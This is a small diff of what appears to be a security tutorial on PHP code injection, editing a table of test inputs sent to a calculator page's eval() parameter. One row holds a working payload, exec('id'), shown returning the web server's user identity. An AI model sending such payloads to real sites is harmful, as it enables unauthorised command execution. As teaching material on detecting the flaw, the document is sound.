@@ -29,7 +29,7 @@ For example, a calculator page passes the `expr` parameter to PHP's `eval()`. Se
 |---------------|--------|
 |`7*6`|`Result: 42`|
 |`phpversion()`|`Result: 8.3.6`|
-|`system('id')`|`uid=33(www-data) gid=33(www-data) groups=33(www-data)`|
+|`exec('id')`|`Result: uid=33(www-data) gid=33(www-data) groups=33(www-data)`|
 |`7*`|`500 Internal Server Error`|
 
 The first value shows that the input is evaluated, the second confirms that it runs as PHP, and the third shows that code injection gives operating system command execution as the web server user.
